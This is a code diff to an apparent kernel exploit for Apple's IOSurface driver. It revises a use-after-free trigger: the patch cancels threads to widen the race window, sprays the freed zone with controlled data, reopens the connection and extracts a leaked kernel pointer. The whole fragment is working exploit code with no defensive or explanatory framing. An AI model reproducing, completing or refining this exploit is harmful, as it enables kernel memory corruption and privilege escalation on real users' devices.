@@ -472,8 +472,8 @@ int iosurface_uaf_trigger(void)
     
     usleep(10000);
     
-    // Step 3: Close connection — triggers UAF
-    printf("[IOSurfaceKRead] Step 3: Closing connection...\n");
+    // Cancel pressure threads before close to widen UAF window
+    for (int i = 0; i < 4; i++) pthread_cancel(threads[i]);
     IOServiceClose(g_iosurface_connect);
     g_iosurface_connect = 0;
     
@@ -481,15 +481,21 @@ int iosurface_uaf_trigger(void)
         pthread_join(threads[i], NULL);
     }
     
-    // Step 4: Wait for zone reuse window
-    printf("[IOSurfaceKRead] Step 4: Waiting for zone reuse...\n");
+    // Wait for zone reuse window
+    printf("[IOSurfaceKRead] Waiting for zone reuse...\n");
     usleep(500000);
     
-    // Step 5: Spray zone with controlled data
+    // Spray zone with controlled data
     iosurface_uaf_spray_zone();
     
-    // Step 6: Extract kptr leak
-    printf("[IOSurfaceKRead] Step 6: Extracting kptr...\n");
+    // Re-open connection for gadget reads (needed before kptr extraction)
+    if (iosurface_uaf_open_connect() != 0) {
+        printf("[IOSurfaceKRead] Failed to reopen after UAF close\n");
+        return -1;
+    }
+    
+    // Extract kptr leak using the reopened connection
+    printf("[IOSurfaceKRead] Extracting kptr...\n");
     uint64_t leaked = iosurface_extract_kptr_leak(g_iosurface_connect, g_uaf_surface_id);
     
     if (leaked) {
@@ -504,9 +510,9 @@ int iosurface_uaf_trigger(void)
         printf("[IOSurfaceKRead] WARNING: No kptr leak extracted\n");
     }
     
-    // Re-open connection for subsequent gadget reads
+    // Open new connection for subsequent gadget reads
     if (iosurface_uaf_open_connect() != 0) {
-        printf("[IOSurfaceKRead] Failed to reopen after UAF\n");
+        printf("[IOSurfaceKRead] Failed to reopen after extraction\n");
         return -1;
     }
     
